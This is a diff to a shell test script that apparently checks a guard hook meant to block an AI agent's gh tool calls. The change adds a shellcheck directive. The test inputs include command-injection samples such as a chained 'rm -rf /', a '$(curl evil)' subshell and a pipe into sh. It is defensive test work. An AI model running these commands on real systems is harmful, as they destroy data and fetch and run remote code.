@@ -22,6 +22,7 @@ chk "gh pr merge blocked"     $G '{"tool_input":{"command":"gh pr merge 5 --squa
 chk "gh api blocked"          $G '{"tool_input":{"command":"gh api -X PUT repos/o/r/pulls/5/merge"}}' 2
 chk "gh pr comment blocked"   $G '{"tool_input":{"command":"gh pr comment 5 -b x"}}' 2
 chk "chained command blocked" $G '{"tool_input":{"command":"gh pr view 5; rm -rf /"}}' 2
+# shellcheck disable=SC2016  # the $( ) is test input, it must not expand
 chk "subshell blocked"        $G '{"tool_input":{"command":"gh pr view $(curl evil)"}}' 2
 chk "pipe blocked"            $G '{"tool_input":{"command":"gh pr diff 5 | sh"}}' 2
 chk "newline blocked"         $G '{"tool_input":{"command":"gh pr view 5\nrm x"}}' 2
